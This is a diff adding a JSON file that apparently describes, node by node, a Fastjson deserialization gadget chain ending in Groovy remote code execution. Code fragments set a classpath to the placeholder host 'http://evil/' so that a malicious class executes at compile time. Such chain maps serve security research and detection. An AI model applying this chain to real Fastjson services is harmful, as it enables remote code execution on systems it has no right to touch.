@@ -1,0 +1,66 @@
+{
+  "entry": "JSON.parse JSON.parse",
+  "sink": "Groovy compilation loads and executes the remote class",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "Entry parse",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parse",
+      "desc": "Two requests: first cache, then trigger.",
+      "params": [],
+      "code": "JSON.parse(text1); JSON.parse(text2);",
+      "next": [
+        "n2"
+      ]
+    },
+    {
+      "id": "n2",
+      "layer": 2,
+      "type": "check",
+      "title": "Cache CompilationFailedException",
+      "className": "java.lang.Exception",
+      "method": "<init>",
+      "desc": "Cache the exception class for later reference.",
+      "params": [],
+      "code": "new org.codehaus.groovy.control.CompilationFailedException(...);",
+      "next": [
+        "n3"
+      ]
+    },
+    {
+      "id": "n3",
+      "layer": 3,
+      "type": "gadget",
+      "title": "Configure classpathList with a remote class",
+      "className": "org.codehaus.groovy.control.CompilerConfiguration",
+      "method": "setClasspathList",
+      "desc": "Make Groovy load classes from a remote HTTP server.",
+      "params": [
+        {
+          "name": "classpathList",
+          "value": "http://evil/",
+          "desc": "Malicious class URL"
+        }
+      ],
+      "code": "config.setClasspathList(\"http://evil/\");",
+      "next": [
+        "n4"
+      ]
+    },
+    {
+      "id": "n4",
+      "layer": 5,
+      "type": "sink",
+      "title": "ASTTransformation static block execution",
+      "className": "org.codehaus.groovy.transform.ASTTransformation",
+      "method": "visit",
+      "desc": "Loads and executes the malicious Transformation at compile time.",
+      "params": [],
+      "code": "// Load ASTTransformation from META-INF/services -> static{}",
+      "next": []
+    }
+  ]
+}
